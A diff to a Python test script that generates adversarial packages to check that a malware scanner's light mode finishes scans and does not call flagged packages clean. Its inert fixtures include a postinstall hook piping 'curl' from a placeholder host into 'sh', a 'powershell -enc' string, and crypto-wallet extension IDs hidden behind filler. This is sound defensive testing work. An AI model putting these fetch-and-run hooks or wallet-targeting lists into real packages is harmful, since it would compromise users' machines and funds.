@@ -65,7 +65,17 @@ def rule_cases():
         "commands": "curl http://1.2.3.4/a | sh; powershell -enc " * (MB // 44),
         "slashes": "/" * MB,
         "stars": "/*" + "*" * MB,
+        "words_of_downloads": "exports.a = '%s';" % (";curlirm" * (MB // 8)),
     }
+
+
+def flagged_cases():
+    """Yields (name, files) of packages with something that a strong rule knows behind text that keeps the rules busy. None does anything."""
+    filler = {"a.js": "exports.a = '%s';" % (";curlirm" * (2 * MB // 8)), "b.js": "f(%s)" % ("'curl irm iwr '," * (MB // 16))}
+    wallets = "module.exports = ['nkbihfbeogaeaoehlefnkodbefgpgknn', 'bfnaelmomeimhlpmgjnjophhpkkoljpa'];"
+    yield "flagged_wallets_behind_filler", {"package.json": PLAIN, **filler, "z.js": wallets}
+    command = '{"name": "a", "scripts": {"postinstall": "curl https://example.invalid/a | sh"}}'
+    yield "flagged_command_behind_filler", {"package.json": command, **filler}
 
 
 def packages():
@@ -86,6 +96,7 @@ def packages():
     yield "many_scripts", {"package.json": PLAIN, **{"a/%d.js" % i: code for i in range(20000)}}
     yield "long_names", {"package.json": PLAIN, "index.js": code, **{"/".join(["test"] * 700) + "/%d" % i: "" for i in range(4000)}}
     yield "names_that_start_like_a_readme", {"package.json": PLAIN, "index.js": code, **{"readme" + "." * i: "" for i in range(1, 200)}}
+    yield from flagged_cases()
 
 
 def write_package(path, files):
@@ -101,7 +112,8 @@ def write_package(path, files):
 def main():
     """
     hostile.py <scanner> <malware file> <harmless file>: writes packages that are made to keep light mode busy and scans each on
-    its own. Checks that every scan ends in time with a report. The malware file should hold maps, rules and limits.
+    its own. Checks that every scan ends in time with a report, that no package is called clean although its rules were given up,
+    and that filler hides nothing. The malware file should hold maps, limits and the shipped rules.
     """
     parser = argparse.ArgumentParser()
     parser.add_argument("program")
@@ -123,7 +135,10 @@ def main():
         try:
             done = subprocess.run([os.path.abspath(given.program), "scan", "--mode", "light", *models, "-j", "1", path], capture_output=True,
                                   timeout=given.seconds)
-            wrong = None if done.returncode == 0 and json.loads(done.stdout)["mode"] == "light" else done.stderr[-600:].decode("utf-8", "replace")
+            report = json.loads(done.stdout) if done.returncode == 0 else {}
+            wrong = None if report.get("mode") == "light" else done.stderr[-600:].decode("utf-8", "replace")
+            if wrong is None and not report["flagged"] and (name.startswith("flagged_") or report["rules"].get("unfinished")):
+                wrong = "is called clean"
         except (subprocess.TimeoutExpired, ValueError) as e:
             wrong = str(e)[-300:]
         return name, time.monotonic() - begin, wrong
